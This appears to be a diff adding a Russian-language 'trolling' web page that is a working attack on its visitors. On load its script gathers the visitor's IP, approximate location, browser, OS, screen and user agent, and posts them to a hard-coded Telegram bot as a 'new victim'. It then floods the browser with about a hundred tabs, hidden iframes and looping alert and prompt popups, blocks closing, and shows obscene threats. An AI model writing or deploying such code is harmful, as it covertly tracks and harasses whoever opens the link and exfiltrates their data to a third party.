@@ -1,0 +1,478 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>GHOST - ВЫ ЗАРАЖЕНЫ</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        
+        body {
+            font-family: 'Courier New', monospace;
+            background: #000;
+            color: #0f0;
+            height: 100vh;
+            overflow: hidden;
+            position: relative;
+        }
+        
+        /* Анимация глитча */
+        .glitch {
+            position: absolute;
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%);
+            text-align: center;
+            z-index: 10;
+            animation: glitch 1s infinite;
+            text-shadow: 2px 2px #f00, -2px -2px #0ff;
+        }
+        
+        @keyframes glitch {
+            0% { transform: translate(-50%, -50%) skew(0deg); opacity: 1; }
+            20% { transform: translate(-52%, -48%) skew(5deg); opacity: 0.8; }
+            40% { transform: translate(-48%, -52%) skew(-5deg); opacity: 0.9; }
+            60% { transform: translate(-51%, -49%) skew(3deg); opacity: 0.7; }
+            80% { transform: translate(-49%, -51%) skew(-3deg); opacity: 0.8; }
+            100% { transform: translate(-50%, -50%) skew(0deg); opacity: 1; }
+        }
+        
+        .glitch h1 {
+            font-size: 72px;
+            margin-bottom: 20px;
+            color: #f00;
+            animation: blink 0.5s infinite;
+        }
+        
+        @keyframes blink {
+            0%, 100% { opacity: 1; }
+            50% { opacity: 0; }
+        }
+        
+        .glitch h2 {
+            font-size: 48px;
+            margin-bottom: 30px;
+            color: #0ff;
+        }
+        
+        .glitch p {
+            font-size: 24px;
+            margin: 10px 0;
+        }
+        
+        .authors {
+            position: absolute;
+            bottom: 20px;
+            left: 20px;
+            color: #f00;
+            font-size: 18px;
+            animation: slide 2s infinite;
+            z-index: 20;
+        }
+        
+        @keyframes slide {
+            0% { left: 20px; }
+            50% { left: 50px; }
+            100% { left: 20px; }
+        }
+        
+        .matrix {
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: black;
+            z-index: 1;
+            opacity: 0.3;
+        }
+        
+        .matrix::after {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: linear-gradient(0deg, rgba(0,255,0,0.1) 0%, transparent 100%);
+            animation: matrix 2s linear infinite;
+        }
+        
+        @keyframes matrix {
+            0% { background-position: 0 0; }
+            100% { background-position: 0 100%; }
+        }
+        
+        .overlay {
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(255,0,0,0.1);
+            z-index: 5;
+            pointer-events: none;
+            animation: pulse 1s infinite;
+        }
+        
+        @keyframes pulse {
+            0%, 100% { opacity: 0.1; }
+            50% { opacity: 0.3; }
+        }
+        
+        .stats {
+            position: absolute;
+            top: 20px;
+            right: 20px;
+            color: #0f0;
+            font-size: 14px;
+            text-align: right;
+            z-index: 30;
+            background: rgba(0,0,0,0.7);
+            padding: 10px;
+            border: 1px solid #0f0;
+            border-radius: 5px;
+        }
+        
+        .warning {
+            position: absolute;
+            bottom: 20px;
+            right: 20px;
+            color: #ff0;
+            font-size: 12px;
+            z-index: 30;
+            animation: shake 0.5s infinite;
+        }
+        
+        @keyframes shake {
+            0%, 100% { transform: translateX(0); }
+            25% { transform: translateX(-5px); }
+            75% { transform: translateX(5px); }
+        }
+        
+        .hidden {
+            display: none;
+        }
+    </style>
+</head>
+<body>
+    <!-- Матричный фон -->
+    <div class="matrix"></div>
+    <div class="overlay"></div>
+    
+    <!-- Главный глитч экран -->
+    <div class="glitch" id="mainScreen">
+        <h1>⚠️ ТРОЛЛИНГ АКТИВИРОВАН ⚠️</h1>
+        <h2>💀 ТЫ ПОПАЛСЯ 💀</h2>
+        <p>Идет сбор данных...</p>
+        <p id="ipInfo">Определение IP...</p>
+        <p id="deviceInfo">Определение устройства...</p>
+        <p id="locationInfo">Определение локации...</p>
+        <div class="stats" id="stats">
+            <div>Время: <span id="timer">0</span>с</div>
+            <div>IP: <span id="ipDisplay">...</span></div>
+            <div>Браузер: <span id="browserDisplay">...</span></div>
+        </div>
+    </div>
+    
+    <!-- Финальная надпись (появится через 3 секунды) -->
+    <div class="glitch hidden" id="finalScreen">
+        <h1 style="color: #f00; font-size: 96px;">💀 ТЕБЕ ПИЗДА 💀</h1>
+        <h2 style="color: #ff0;">от @xcvoiij</h2>
+        <p style="color: #0ff;">Твои данные уже у нас</p>
+        <p style="color: #0f0;">IP: <span id="victimIp"></span></p>
+        <p style="color: #0f0;">Устройство: <span id="victimDevice"></span></p>
+        <p style="color: #0f0;">Браузер: <span id="victimBrowser"></span></p>
+        <p style="color: #0f0;">ОС: <span id="victimOs"></span></p>
+        <p style="color: #0f0;">Экран: <span id="victimScreen"></span></p>
+        <p style="color: #0f0;">Время: <span id="victimTime"></span></p>
+    </div>
+    
+    <div class="authors">👻 @xcvoiij 👻</div>
+    <div class="warning">⚠️ НЕ ЗАКРЫВАЙ ЭТУ СТРАНИЦУ ⚠️</div>
+
+    <script>
+        // ТВОЙ ТЕЛЕГРАМ БОТ
+        const TELEGRAM_BOT_TOKEN = '8230479699:AAF6RDeB93rYBBEhsMmqYaSWCewFLqrdrYU';  // ЗАМЕНИ НА СВОЙ ТОКЕН
+        const TELEGRAM_CHAT_ID = '8561249518';  // ЗАМЕНИ НА СВОЙ CHAT ID
+        
+        // Функция отправки в Telegram
+        async function sendToTelegram(data) {
+            try {
+                const message = `
+🔥 НОВАЯ ЖЕРТВА ПОЙМАНА! 🔥
+
+👤 IP: ${data.ip}
+📱 Устройство: ${data.device}
+🌐 Браузер: ${data.browser}
+💻 ОС: ${data.os}
+📺 Экран: ${data.screen}
+⏰ Время: ${data.time}
+📍 Локация: ${data.location || 'Не определена'}
+🔍 User Agent: ${data.userAgent}
+
+👻 Атака: @xcvoiij
+                `;
+                
+                const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`;
+                const response = await fetch(url, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json',
+                    },
+                    body: JSON.stringify({
+                        chat_id: TELEGRAM_CHAT_ID,
+                        text: message,
+                        parse_mode: 'HTML'
+                    })
+                });
+                
+                console.log('Отправлено в Telegram:', await response.json());
+            } catch (e) {
+                console.error('Ошибка отправки в Telegram:', e);
+            }
+        }
+        
+        // Сбор информации о жертве
+        function collectVictimInfo() {
+            const info = {
+                ip: 'Не определен',
+                device: 'Не определено',
+                browser: 'Не определен',
+                os: 'Не определена',
+                screen: `${window.screen.width}x${window.screen.height}`,
+                time: new Date().toLocaleString(),
+                userAgent: navigator.userAgent,
+                location: 'Не определена'
+            };
+            
+            // Определение браузера
+            const ua = navigator.userAgent;
+            if (ua.includes('Chrome')) info.browser = 'Chrome';
+            else if (ua.includes('Firefox')) info.browser = 'Firefox';
+            else if (ua.includes('Safari')) info.browser = 'Safari';
+            else if (ua.includes('Edge')) info.browser = 'Edge';
+            else if (ua.includes('Opera')) info.browser = 'Opera';
+            
+            // Определение ОС
+            if (ua.includes('Windows')) info.os = 'Windows';
+            else if (ua.includes('Mac')) info.os = 'MacOS';
+            else if (ua.includes('Linux')) info.os = 'Linux';
+            else if (ua.includes('Android')) info.os = 'Android';
+            else if (ua.includes('iPhone') || ua.includes('iPad')) info.os = 'iOS';
+            
+            // Определение устройства
+            if (ua.includes('Mobile')) info.device = 'Мобильное устройство';
+            else info.device = 'Компьютер/Планшет';
+            
+            return info;
+        }
+        
+        // Получение IP через несколько сервисов
+        async function getIP() {
+            const services = [
+                'https://api.ipify.org?format=json',
+                'https://api.myip.com',
+                'https://ipapi.co/json/',
+                'https://jsonip.com'
+            ];
+            
+            for (const service of services) {
+                try {
+                    const response = await fetch(service);
+                    const data = await response.json();
+                    
+                    // Парсим разные форматы ответов
+                    let ip = data.ip || data.query || data.ip_address;
+                    if (ip) {
+                        // Пытаемся получить геолокацию
+                        try {
+                            const geoResponse = await fetch(`https://ipapi.co/${ip}/json/`);
+                            const geoData = await geoResponse.json();
+                            return {
+                                ip: ip,
+                                location: `${geoData.city || ''}, ${geoData.country_name || ''}`.trim() || 'Не определена'
+                            };
+                        } catch {
+                            return { ip: ip, location: 'Не определена' };
+                        }
+                    }
+                } catch (e) {
+                    console.log(`Ошибка сервиса ${service}:`, e);
+                }
+            }
+            
+            return { ip: 'Не определен', location: 'Не определена' };
+        }
+        
+        // Таймер
+        let seconds = 0;
+        setInterval(() => {
+            seconds++;
+            document.getElementById('timer').textContent = seconds;
+        }, 1000);
+        
+        // Основная функция
+        async function main() {
+            // Собираем информацию
+            const info = collectVictimInfo();
+            document.getElementById('ipDisplay').textContent = 'Получение...';
+            document.getElementById('browserDisplay').textContent = info.browser;
+            
+            // Получаем IP
+            const ipData = await getIP();
+            info.ip = ipData.ip;
+            info.location = ipData.location;
+            
+            // Обновляем отображение
+            document.getElementById('ipInfo').innerHTML = `IP: ${info.ip}`;
+            document.getElementById('deviceInfo').innerHTML = `Устройство: ${info.device} (${info.os})`;
+            document.getElementById('locationInfo').innerHTML = `Локация: ${info.location}`;
+            document.getElementById('ipDisplay').textContent = info.ip;
+            
+            // Отправляем в Telegram
+            await sendToTelegram(info);
+            
+            // Через 3 секунды показываем финальную надпись
+            setTimeout(() => {
+                document.getElementById('mainScreen').classList.add('hidden');
+                
+                // Заполняем финальную информацию
+                document.getElementById('victimIp').textContent = info.ip;
+                document.getElementById('victimDevice').textContent = info.device;
+                document.getElementById('victimBrowser').textContent = info.browser;
+                document.getElementById('victimOs').textContent = info.os;
+                document.getElementById('victimScreen').textContent = info.screen;
+                document.getElementById('victimTime').textContent = info.time;
+                
+                document.getElementById('finalScreen').classList.remove('hidden');
+                
+                // ЗАПУСКАЕМ АТАКУ - ОТКРЫВАЕМ КУЧУ ВКЛАДОК
+                startTabFlood();
+            }, 3000);
+        }
+        
+        // Функция для открытия множества вкладок
+        function startTabFlood() {
+            console.log('💀 ЗАПУСК АТАКИ... 💀');
+            
+            // Список сайтов для открытия
+            const sites = [
+                'https://www.google.com',
+                'https://www.youtube.com',
+                'https://www.facebook.com',
+                'https://www.amazon.com',
+                'https://www.wikipedia.org',
+                'https://www.reddit.com',
+                'https://www.twitter.com',
+                'https://www.instagram.com',
+                'https://www.linkedin.com',
+                'https://www.netflix.com',
+                'https://www.twitch.tv',
+                'https://www.github.com',
+                'https://www.stackoverflow.com',
+                'https://www.medium.com',
+                'https://www.quora.com',
+                'https://www.pinterest.com',
+                'https://www.tumblr.com',
+                'https://www.flickr.com',
+                'https://www.imdb.com',
+                'https://www.spotify.com'
+            ];
+            
+            // Открываем 100 вкладок с задержкой
+            for (let i = 0; i < 100; i++) {
+                setTimeout(() => {
+                    try {
+                        const randomSite = sites[Math.floor(Math.random() * sites.length)];
+                        window.open(randomSite + '?id=' + i + '_' + Math.random(), '_blank');
+                    } catch (e) {}
+                }, i * 50); // Задержка 50мс между открытиями
+            }
+            
+            // Дополнительная атака через iframe
+            for (let i = 0; i < 50; i++) {
+                setTimeout(() => {
+                    try {
+                        const iframe = document.createElement('iframe');
+                        iframe.src = sites[i % sites.length];
+                        iframe.style.width = '0';
+                        iframe.style.height = '0';
+                        iframe.style.opacity = '0';
+                        document.body.appendChild(iframe);
+                    } catch (e) {}
+                }, i * 100);
+            }
+            
+            // Атака через window.open в цикле
+            setTimeout(() => {
+                for (let j = 0; j < 50; j++) {
+                    try {
+                        window.open('about:blank', '_blank');
+                    } catch (e) {}
+                }
+            }, 2000);
+            
+            // Попапы
+            setTimeout(() => {
+                for (let k = 0; k < 20; k++) {
+                    try {
+                        alert('💀 ТЫ В ЛОВУШКЕ 💀');
+                        prompt('ВВЕДИ КОД ДЛЯ ОСТАНОВКИ:');
+                    } catch (e) {}
+                }
+            }, 3000);
+        }
+        
+        // Запускаем при загрузке
+        window.onload = main;
+        
+        // Блокировка закрытия
+        window.onbeforeunload = function() {
+            return '⚠️ НЕ ЗАКРЫВАЙ! ТВОИ ДАННЫЕ ЕЩЕ СОБИРАЮТСЯ ⚠️';
+        };
+        
+        // Дополнительный сбор информации
+        try {
+            // Пытаемся получить геолокацию если разрешено
+            if (navigator.geolocation) {
+                navigator.geolocation.getCurrentPosition(
+                    function(position) {
+                        console.log('GPS:', position.coords.latitude, position.coords.longitude);
+                        // Можно отправить в Telegram
+                    },
+                    function(error) {
+                        console.log('GPS отказано');
+                    }
+                );
+            }
+            
+            // Получаем информацию о батарее
+            if (navigator.getBattery) {
+                navigator.getBattery().then(function(battery) {
+                    console.log('Батарея:', battery.level * 100 + '%');
+                });
+            }
+            
+            // Получаем информацию о сети
+            if (navigator.connection) {
+                console.log('Тип сети:', navigator.connection.effectiveType);
+            }
+            
+            // Получаем информацию о памяти
+            if (navigator.deviceMemory) {
+                console.log('Память:', navigator.deviceMemory + 'GB');
+            }
+            
+            // Получаем информацию о процессоре
+            if (navigator.hardwareConcurrency) {
+                console.log('Ядра CPU:', navigator.hardwareConcurrency);
+            }
+        } catch (e) {}
+    </script>
+</body>
+</html>
